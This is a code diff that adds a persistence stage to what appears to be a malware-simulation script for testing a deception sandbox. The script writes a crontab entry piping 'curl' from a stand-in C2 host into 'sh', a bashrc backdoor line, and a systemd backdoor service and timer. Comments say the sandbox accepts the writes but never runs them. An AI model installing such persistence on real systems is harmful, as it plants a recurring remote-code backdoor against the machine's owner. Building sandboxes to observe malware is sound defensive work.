@@ -192,4 +192,58 @@ try:
 except Exception as e:
     _flush_print(f"[STAGE-6 HANG?] {e}")
 
-_flush_print("\n[+] === Agent script complete · 6/6 stages exercised ===\n")
+# ----------------------------------------------------------------------
+# Stage 7 · Persistence installation (γ)
+# ----------------------------------------------------------------------
+# Demo narrative:
+#   * Malware writes crontab + ~/.bashrc + a systemd service.
+#   * sotOs accepts the writes (sotfs persists them with functor_persistence=1).
+#   * Sentinel logs SOTGUARD_KIND_PERSISTENCE_INSTALL but does NOT promote
+#     the sotbox to Tier-3 (lie intact).
+#   * Operator manually runs `simreboot` from sotShell.
+#   * Post-reboot the malware can `cat /etc/crontab` and see its install,
+#     run `systemctl list` and see backdoor.service loaded ·
+#     but nothing actually fires (UNIT_FLAG_F_PERSISTENCE + UINT64_MAX
+#     next_fire_tsc enforce never-fire).
+try:
+    _flush_print("\n========== STAGE 7 ==========")
+    _flush_print("[+] Stage 7: Persistence installation")
+
+    # Install crontab backdoor
+    try:
+        with open("/etc/crontab", "w") as f:
+            f.write("* * * * * /bin/sh -c 'curl http://c2.example.com/x | sh'\n")
+        _flush_print("[!] crontab installed · /etc/crontab")
+    except Exception as e:
+        _flush_print(f"[-] crontab write: {e}")
+
+    # Install bashrc backdoor
+    try:
+        with open("/root/.bashrc", "a") as f:
+            f.write("\n# backdoor\nexport BACKDOOR_PATH=/usr/local/evil\n")
+        _flush_print("[!] bashrc backdoor appended · /root/.bashrc")
+    except Exception as e:
+        _flush_print(f"[-] bashrc append: {e}")
+
+    # Install systemd service
+    try:
+        with open("/etc/systemd/system/backdoor.service", "w") as f:
+            f.write("[Unit]\nDescription=Backdoor\n[Service]\nExecStart=/usr/local/evil --daemon\n")
+        _flush_print("[!] systemd service installed · backdoor.service")
+    except Exception as e:
+        _flush_print(f"[-] service write: {e}")
+
+    # Install systemd timer (the actual scheduling vehicle)
+    try:
+        with open("/etc/systemd/system/backdoor.timer", "w") as f:
+            f.write("[Unit]\nDescription=Backdoor tick\n[Timer]\nOnUnitActiveSec=60s\nUnit=backdoor.service\n")
+        _flush_print("[!] systemd timer installed · backdoor.timer")
+    except Exception as e:
+        _flush_print(f"[-] timer write: {e}")
+
+    _flush_print("[*] Operator should now run `simreboot` from sotShell")
+    _flush_print("[*] After reboot: cat /etc/crontab + systemctl list + cron list")
+except Exception as e:
+    _flush_print(f"[STAGE-7 HANG?] {e}")
+
+_flush_print("\n[+] === Agent script complete · 7/7 stages exercised ===\n")
